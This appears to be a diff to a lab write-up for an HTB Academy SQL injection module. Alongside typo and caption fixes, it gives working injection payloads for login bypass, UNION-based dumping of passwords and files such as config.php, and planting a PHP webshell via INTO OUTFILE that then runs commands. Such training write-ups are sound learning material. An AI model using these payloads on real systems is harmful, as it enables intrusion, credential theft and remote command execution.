@@ -69,20 +69,20 @@ This method will be referred as 'default login' throughout the module.
 
 #### Technical Methodology & Exploit Execution:
 
-first – lets default login to the mssql server with the provided
+first – let's default login to the mssql server with the provided
 credentials 'root:password':
 
-We are presented with the mssql CLI,lets enter in it
+We are presented with the mssql CLI,let's enter in it
 ```bash
 show databases;
 ```
 to display the databases:
 
 ![Figure 2.1 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p002_01.jpg)
-*_Figure 2.1 — Lab execution and output verification (Page 2)_*
+*Figure 2.1 — Lab execution and output verification (Page 2)*
 
 ![Figure 2.2 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p002_02.jpg)
-*_Figure 2.2 — Lab execution and output verification (Page 2)_*
+*Figure 2.2 — Lab execution and output verification (Page 2)*
 
 
 ### SQL Statements
@@ -94,7 +94,7 @@ to display the databases:
 
 #### Technical Methodology & Exploit Execution:
 
-continuing from the previous section – lets use the employees
+continuing from the previous section – let's use the employees
 database:
 ```bash
 use employees;
@@ -110,30 +110,29 @@ show tables;
 
 We will proceed with the 'departments' table.
 
-Lets take a look at its columns:
+Let's take a look at its columns:
 
 ![Figure 3.1 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p003_01.jpg)
-*_Figure 3.1 — Lab execution and output verification (Page 3)_*
+*Figure 3.1 — Lab execution and output verification (Page 3)*
 
 ![Figure 3.2 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p003_02.jpg)
-*_Figure 3.2 — Lab execution and output verification (Page 3)_*
+*Figure 3.2 — Lab execution and output verification (Page 3)*
 
 
 describe departments;
 
 We have 'dept_name' and 'dept_no', we are provided with the 'dept_name'
-'Development', and we need to find the matching 'dept_no'. For that we will
+'Development', and we need to find the matching 'dept_no'. For that we will use the query:
 ```bash
-use the query:
 select dept_no from departments where dept_name =
 "Development";
 ```
 
 ![Figure 4.1 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p004_01.jpg)
-*_Figure 4.1 — Lab execution and output verification (Page 4)_*
+*Figure 4.1 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.2 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p004_02.jpg)
-*_Figure 4.2 — Lab execution and output verification (Page 4)_*
+*Figure 4.2 — Lab execution and output verification (Page 4)*
 
 
 ### Query Results
@@ -156,10 +155,10 @@ select last_name from employees where first_name like 'Bar%'
 and DATE(hire_date) = '1990-01-01';
 
 ![Figure 5.1 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p005_01.jpg)
-*_Figure 5.1 — Lab execution and output verification (Page 5)_*
+*Figure 5.1 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.2 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p005_02.jpg)
-*_Figure 5.2 — Lab execution and output verification (Page 5)_*
+*Figure 5.2 — Lab execution and output verification (Page 5)*
 
 
 ### SQL Operators
@@ -175,15 +174,15 @@ continuing from the previous section - let's check 'titles' columns first:
 describe titles;
 
 
-Now that we know the name of the columns, lets run the query:
+Now that we know the name of the columns, let's run the query:
 select COUNT(*) from titles where emp_no > 10000 or title
 not like '%engineer%';
 
 ![Figure 6.1 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p006_01.jpg)
-*_Figure 6.1 — Lab execution and output verification (Page 6)_*
+*Figure 6.1 — Lab execution and output verification (Page 6)*
 
 ![Figure 6.2 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p006_02.jpg)
-*_Figure 6.2 — Lab execution and output verification (Page 6)_*
+*Figure 6.2 — Lab execution and output verification (Page 6)*
 
 
 ### Subverting Query Logic
@@ -195,21 +194,21 @@ not like '%engineer%';
 
 #### Technical Methodology & Exploit Execution:
 
-lets enter the target machine URL in the browser:
+let's enter the target machine URL in the browser:
 `http://<target-IP>:<target-port>`
 
 
 There are several sql injections we can do here:
 Method 1: we will use 'or injection':
-userame:
+username:
 tom' or '1'='1
 password: `<any>`
 
 ![Figure 7.1 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p007_01.jpg)
-*_Figure 7.1 — Lab execution and output verification (Page 7)_*
+*Figure 7.1 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.2 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p007_02.jpg)
-*_Figure 7.2 — Lab execution and output verification (Page 7)_*
+*Figure 7.2 — Lab execution and output verification (Page 7)*
 
 
 Method 2: we will use comment:
@@ -218,13 +217,13 @@ tom' -- '
 password:`<any>`:
 
 ![Figure 8.1 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p008_01.jpg)
-*_Figure 8.1 — Lab execution and output verification (Page 8)_*
+*Figure 8.1 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.2 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p008_02.png)
-*_Figure 8.2 — Lab execution and output verification (Page 8)_*
+*Figure 8.2 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.3 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p008_03.jpg)
-*_Figure 8.3 — Lab execution and output verification (Page 8)_*
+*Figure 8.3 — Lab execution and output verification (Page 8)*
 
 
 ### Using Comments
@@ -242,10 +241,10 @@ Username:
 password: `<any>`
 
 ![Figure 9.1 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p009_01.jpg)
-*_Figure 9.1 — Lab execution and output verification (Page 9)_*
+*Figure 9.1 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p009_02.jpg)
-*_Figure 9.2 — Lab execution and output verification (Page 9)_*
+*Figure 9.2 — Lab execution and output verification (Page 9)*
 
 
 ### Union Clause
@@ -257,7 +256,7 @@ password: `<any>`
 
 #### Technical Methodology & Exploit Execution:
 
-first, lets default login to the targat machine with the credentials
+first, let's default login to the target machine with the credentials
 'root:password':
 
 and we go back to the 'employees' database used in previous sections:
@@ -270,13 +269,13 @@ dept_no AS id, dept_name AS name, NULL AS other_info FROM
 departments) AS combined;
 
 ![Figure 10.1 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p010_01.jpg)
-*_Figure 10.1 — Lab execution and output verification (Page 10)_*
+*Figure 10.1 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.2 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p010_02.jpg)
-*_Figure 10.2 — Lab execution and output verification (Page 10)_*
+*Figure 10.2 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.3 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p010_03.jpg)
-*_Figure 10.3 — Lab execution and output verification (Page 10)_*
+*Figure 10.3 — Lab execution and output verification (Page 10)*
 
 
 ### Union Injection
@@ -288,26 +287,26 @@ departments) AS combined;
 
 #### Technical Methodology & Exploit Execution:
 
-first, lets enter the target website on the browser:
+first, let's enter the target website on the browser:
 `http://<target-IP>:<target-port>`
 we get to this search page:
 
-Random search of port code, lets say 'jp' will give us this:
+Random search of port code, let's say 'jp' will give us this:
 
-However we can run my-sql injection here, lets try random payload to test it:
+However we can run my-sql injection here, let's try random payload to test it:
 ' order by 2-- -
 
 
 *the extra dash (-) at the end, to show that there is a space after (--). *
 
 ![Figure 11.1 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p011_01.jpg)
-*_Figure 11.1 — Lab execution and output verification (Page 11)_*
+*Figure 11.1 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.2 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p011_02.jpg)
-*_Figure 11.2 — Lab execution and output verification (Page 11)_*
+*Figure 11.2 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.3 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p011_03.jpg)
-*_Figure 11.3 — Lab execution and output verification (Page 11)_*
+*Figure 11.3 — Lab execution and output verification (Page 11)*
 
 
 We will repeat the process for values 3,4... and 5:
@@ -320,15 +319,15 @@ columns, of course for different table with different columns number we will
 have to adjust the command accordingly, for example for table with 2 columns
 we will run 'cn' UNION select 1,2-- -'. *
 
-Now that we know the table has 4 colunmns, we can run the query to retrieve
+Now that we know the table has 4 columns, we can run the query to retrieve
 the 'user()':
 jp' UNION SELECT 1,user(),3,4-- -
 
 ![Figure 12.1 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p012_01.png)
-*_Figure 12.1 — Lab execution and output verification (Page 12)_*
+*Figure 12.1 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.2 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p012_02.png)
-*_Figure 12.2 — Lab execution and output verification (Page 12)_*
+*Figure 12.2 — Lab execution and output verification (Page 12)*
 
 
 ### Database Enumeration
@@ -345,7 +344,7 @@ newuser' UNION SELECT 1, password, 3, 4 FROM ilfreight.users
 WHERE username='newuser'-- -
 
 ![Figure 13.1 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p013_01.png)
-*_Figure 13.1 — Lab execution and output verification (Page 13)_*
+*Figure 13.1 — Lab execution and output verification (Page 13)*
 
 
 ### Reading Files
@@ -366,7 +365,7 @@ grantee="'root'@'localhost'"-- -
 
 We have 'FILE' permission.
 
-Lets try to read the 'search.php' file (the same code file that displayes the
+Let's try to read the 'search.php' file (the same code file that displays the
 website we use):
 jp' UNION SELECT 1, LOAD_FILE("/var/www/html/search.php"),
 3, 4-- -
@@ -374,26 +373,26 @@ jp' UNION SELECT 1, LOAD_FILE("/var/www/html/search.php"),
 we get this:
 
 ![Figure 14.1 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p014_01.jpg)
-*_Figure 14.1 — Lab execution and output verification (Page 14)_*
+*Figure 14.1 — Lab execution and output verification (Page 14)*
 
 
-The whole source code doesn't renders well on the browser so lets read it on
+The whole source code doesn't renders well on the browser so let's read it on
 the source code (right click  →  'View Page Source'):
 
 Somewhere in the source code (line 59), we get to this reference of
 'config.php' file, the lack of prefix path indicates it is in the same directory as
-the 'config.php', so lets open that file via a similar manner:
+the 'config.php', so let's open that file via a similar manner:
 jp' UNION SELECT 1, LOAD_FILE("/var/www/html/config.php"),
 3, 4-- -
 
 ![Figure 15.1 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p015_01.jpg)
-*_Figure 15.1 — Lab execution and output verification (Page 15)_*
+*Figure 15.1 — Lab execution and output verification (Page 15)*
 
 ![Figure 15.2 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p015_02.jpg)
-*_Figure 15.2 — Lab execution and output verification (Page 15)_*
+*Figure 15.2 — Lab execution and output verification (Page 15)*
 
 ![Figure 15.3 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p015_03.jpg)
-*_Figure 15.3 — Lab execution and output verification (Page 15)_*
+*Figure 15.3 — Lab execution and output verification (Page 15)*
 
 
 ### Writing Files
@@ -405,7 +404,7 @@ jp' UNION SELECT 1, LOAD_FILE("/var/www/html/config.php"),
 
 #### Technical Methodology & Exploit Execution:
 
-first lets confirm that we can read/write files to any location in the
+first let's confirm that we can read/write files to any location in the
 machine:
 jp' UNION SELECT 1, variable_name, variable_value, 4 FROM
 information_schema.global_variables where
@@ -414,7 +413,7 @@ variable_name="secure_file_priv"-- -
 
 Empty value means we can.
 
-Now lets write our webshell to the machine:
+Now let's write our webshell to the machine:
 jp' union select "",'<?php system($_REQUEST[0]); ?>', "", ""
 into outfile '/var/www/html/shell.php'-- -
 
@@ -422,13 +421,13 @@ into outfile '/var/www/html/shell.php'-- -
 The page itself wont show anything interesting here.
 
 ![Figure 16.1 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p016_01.png)
-*_Figure 16.1 — Lab execution and output verification (Page 16)_*
+*Figure 16.1 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.2 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p016_02.jpg)
-*_Figure 16.2 — Lab execution and output verification (Page 16)_*
+*Figure 16.2 — Lab execution and output verification (Page 16)*
 
 
-However lets go in the browser to
+However let's go in the browser to
 `http://<target-IP>:<target-port>/shell.php?0=id`
 to test the webshell:
 
@@ -438,17 +437,17 @@ Now we need to find the flag, it would be in the parent directory:
 `http://<target-IP>:<target-port>/shell.php?0=ls ..`
 
 
-Lets take it:
+Let's take it:
 `http://<target-IP>:<target-port>/shell.php?0=cat ../flag.txt`
 
 ![Figure 17.1 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p017_01.jpg)
-*_Figure 17.1 — Lab execution and output verification (Page 17)_*
+*Figure 17.1 — Lab execution and output verification (Page 17)*
 
 ![Figure 17.2 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p017_02.jpg)
-*_Figure 17.2 — Lab execution and output verification (Page 17)_*
+*Figure 17.2 — Lab execution and output verification (Page 17)*
 
 ![Figure 17.3 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p017_03.jpg)
-*_Figure 17.3 — Lab execution and output verification (Page 17)_*
+*Figure 17.3 — Lab execution and output verification (Page 17)*
 
 
 ### Capstone: Skills Assessment
@@ -460,7 +459,7 @@ Lets take it:
 
 #### Technical Methodology & Exploit Execution:
 
-lets start with opening the target website on the browser:
+let's start with opening the target website on the browser:
 `http://<target-IP>:<target-port>`
 
 
@@ -476,17 +475,21 @@ and password: `<any>`
 detect. *
 
 ![Figure 18.1 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p018_01.jpg)
-*_Figure 18.1 — Lab execution and output verification (Page 18)_*
+*Figure 18.1 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.2 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p018_02.jpg)
-*_Figure 18.2 — Lab execution and output verification (Page 18)_*
+*Figure 18.2 — Lab execution and output verification (Page 18)*
 
 
 We get to the dashboard page, where we can see some payroll information,
 and more importantly – search field which is sql-injection vulnerable.
 We will use it to write a php webshell file (we of course know the website is
+
+```bash
 php based on the page extension).
-First lets confirm we have the permissions to do so:
+```
+
+First let's confirm we have the permissions to do so:
 jp' UNION SELECT 1, 2, variable_name, variable_value, 5 FROM
 information_schema.global_variables where
 variable_name="secure_file_priv"-- -
@@ -495,7 +498,7 @@ detect. *
 
 Empty value means we do.
 
-Lets write the file – we can write that to the /dashboard' directory (which we
+Let's write the file – we can write that to the /dashboard' directory (which we
 can notice exists from the URL:
 jp' union select "",'<?php system($_REQUEST[0]); ?>', "",
 "", "" into outfile '/var/www/html/dashboard/shell.php'-- -
@@ -503,30 +506,30 @@ jp' union select "",'<?php system($_REQUEST[0]); ?>', "",
 access denied. *
 
 ![Figure 19.1 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p019_01.png)
-*_Figure 19.1 — Lab execution and output verification (Page 19)_*
+*Figure 19.1 — Lab execution and output verification (Page 19)*
 
 ![Figure 19.2 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p019_02.png)
-*_Figure 19.2 — Lab execution and output verification (Page 19)_*
+*Figure 19.2 — Lab execution and output verification (Page 19)*
 
 
 We won't see anything  on the dashboard after the file write query, however –
-lets test the webshell on the brower URL:
+let's test the webshell on the browser URL:
 `http://<target-IP>:<target-port>/shell.php?0=ls /`
 
 
-The flag's file name is 'flag_cae1dadcd174.txt'. lets cat it:
+The flag's file name is 'flag_cae1dadcd174.txt'. let's cat it:
 
 `http://<target-IP>:<target-port>/shell.php?0=cat`
 /flag_cae1dadcd174.txt
 
 ![Figure 20.1 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p020_01.png)
-*_Figure 20.1 — Lab execution and output verification (Page 20)_*
+*Figure 20.1 — Lab execution and output verification (Page 20)*
 
 ![Figure 20.2 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p020_02.jpg)
-*_Figure 20.2 — Lab execution and output verification (Page 20)_*
+*Figure 20.2 — Lab execution and output verification (Page 20)*
 
 ![Figure 20.3 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p020_03.jpg)
-*_Figure 20.3 — Lab execution and output verification (Page 20)_*
+*Figure 20.3 — Lab execution and output verification (Page 20)*
 
 
 ---
